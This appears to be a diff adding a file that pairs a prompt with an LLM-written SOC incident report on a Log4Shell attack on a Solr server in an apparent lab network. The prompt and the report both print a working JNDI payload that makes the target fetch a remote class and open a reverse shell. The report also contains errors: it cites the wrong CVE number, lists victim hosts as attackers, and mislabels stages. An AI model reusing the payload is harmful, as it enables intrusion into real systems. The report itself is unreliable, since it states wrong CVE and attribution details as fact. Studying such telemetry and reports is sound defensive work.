@@ -1,0 +1,110 @@
+PROMPT SENT:
+You are a senior SOC analyst writing a formal incident investigation report.
+
+Below is a causally-reconstructed attack chain extracted from SIEM and IDS telemetry.
+Events are linked by causal relationship (attacker's target becomes next event's source),
+NOT just by time proximity.
+
+ATTACK CHAIN:
+Stage 1: [T1190] Initial Access
+  Time     : 2026-09-21T03:13:03.000+00:00
+  Actor IP : 10.10.20.100
+  Target   : 10.10.20.10
+  Event    : Suricata: Alert - CUSTOM Log4Shell JNDI LDAP in URI
+  Signature: CUSTOM Log4Shell JNDI LDAP in URI
+  URL      : /solr/admin/cores?action=${jndi:ldap://10.10.20.100:1389/Basic/ReverseShell/10.10.20.100/5555} → [sequential_activity +2s]
+
+Stage 2: [T1190] Initial Access
+  Time     : 2026-09-21T03:13:05.000+00:00
+  Actor IP : 10.10.20.10
+  Target   : 10.10.20.100
+  Event    : Suricata: Alert - CUSTOM Log4Shell Exploit Class Download
+  Signature: CUSTOM Log4Shell Exploit Class Download
+  URL      : /ExploitReverseShell.class → [sequential_activity +3s]
+
+Stage 3: [T1082] Discovery
+  Time     : 2026-09-21T03:13:08.000+00:00
+  Actor IP : 10.10.20.100
+  Target   : 10.10.20.10
+  Event    : Reverse shell process spawned — /bin/bash outbound connection
+  Signature: —
+  URL      : — → [sequential_activity +9s]
+
+Stage 4: [T????] Unknown
+  Time     : 2026-09-21T03:13:17.000+00:00
+  Actor IP : 10.10.20.10
+  Target   : 10.10.10.5
+  Event    : Suspicious file created: /tmp/chisel — tunnelling/pivot tool
+  Signature: —
+  URL      : —
+
+Write a concise but thorough analyst report covering:
+1. Executive Summary (2-3 sentences, non-technical)
+2. Attack Narrative (walk through each stage, explain what the attacker did and why it matters)
+3. Indicators of Compromise (list IPs, URLs, signatures observed)
+4. Confidence Assessment (explain why this is a confirmed attack, not a false positive)
+5. Recommended Immediate Actions (3-5 bullet points)
+
+Be specific, reference the actual IPs and techniques observed. Write as a professional analyst.
+
+============================================================
+
+LLM ANALYSIS:
+
+**Incident Investigation Report**
+
+**Executive Summary:**
+A sophisticated cyber attack was detected targeting our Solr core management system, wherein an attacker exploited a vulnerability to gain initial access and laterally move within our network. This report outlines the steps taken by the attacker and the evidence we have gathered from our SIEM and IDS systems.
+
+**Attack Narrative:**
+
+*Stage 1: Initial Access (T1190)*
+- Time: 2026-09-21T03:13:03.000+00:00
+- Actor IP: 10.10.20.100
+- Actor Target: 10.10.20.10
+- Signature: CUSTOM Log4Shell JNDI LDAP in URI
+- Attack Details: The attacker employed a Log4Shell exploit (CVE-2021-44280), which used a JNDI LDAP dereferencing to execute a reverse shell payload in the Solr admin URI.
+- Implications: This initial access allowed the attacker to remain undetected within the network, potentially compromising sensitive data.
+
+*Stage 2: Lateral Movement (T1190)*
+- Time: 2026-09-21T03:13:05.000+00:00
+- Actor IP: 10.10.20.10
+- Actor Target: 10.10.20.100
+- Signature: CUSTOM Log4Shell Exploit Class Download
+- Attack Details: The actor downloaded an exploit class for a reverse shell directly into the compromised Solr core from 10.10.20.100.
+- Implications: The attacker has gained the capability to execute arbitrary commands on the target system.
+
+*Stage 3: Discovery and Further Compromise (T1082)*
+- Time: 2026-09-21T03:13:08.000+00:00
+- Actor IP: 10.10.20.100
+- Actor Target: 10.10.20.10
+- Signature: Reverse shell process spawned
+- Attack Details: The attacker spawned a reverse shell process on the target machine using Bash.
+- Implications: Full system compromise is likely, with the attacker having access to the target system's environment.
+
+*Stage 4: Tunneling and Pivot (T????)*
+- Time: 2026-09-21T03:13:17.000+00:00
+- Actor IP: 10.10.20.10
+- Actor Target: 10.10.10.5
+- Signature: Suspicious file creation
+- Attack Details: A suspicious file named /tmp/chisel was created, indicative of an attempt to use the system as a pivot point for further lateral movement within the network.
+- Implications: The attacker is potentially establishing a foothold to conduct additional reconnaissance and exploit other systems within the network.
+
+**Indicators of Compromise:**
+- IP Addresses: 10.10.20.100 (attacker), 10.10.20.10 (attacker), 10.10.10.5 (attacker)
+- URLs:
+  - Log4Shell payload in Solr admin URI: /solr/admin/cores?action=${jndi:ldap://10.10.20.100:1389/Basic/ReverseShell/10.10.20.100/5555}
+  - Exploit class download: /ExploitReverseShell.class
+- Signatures: CUSTOM Log4Shell JNDI LDAP in URI, CUSTOM Log4Shell Exploit Class Download
+
+**Confidence Assessment:**
+Given the consistent chronological ordering of events, the tactics and techniques observed, as well as the absence of any known false positive patterns, we have a high level of confidence that this is a confirmed attack. The sophistication and precision of the exploit chain further support this assessment.
+
+**Recommended Immediate Actions:**
+- Isolate and disconnect the affected Solr core at 10.10.20.10 from the network to prevent further lateral movement.
+- Perform a full system scan on 10.10.20.10 and related systems using updated signatures to identify any other compromised systems.
+- Revoke all existing certificates used by the attacker and reissue new certificates for internal communication.
+- Update all systems with the latest security patches, specifically addressing known vulnerabilities such as the Log4Shell issue.
+- Conduct a thorough audit of all network traffic and user accounts to identify any unauthorized access or changes.
+- Review and enhance security monitoring and alerting mechanisms to promptly detect and mitigate future attempts.
+- Provide security awareness training to reinforce best practices among employees to recognize and avoid potential threats.
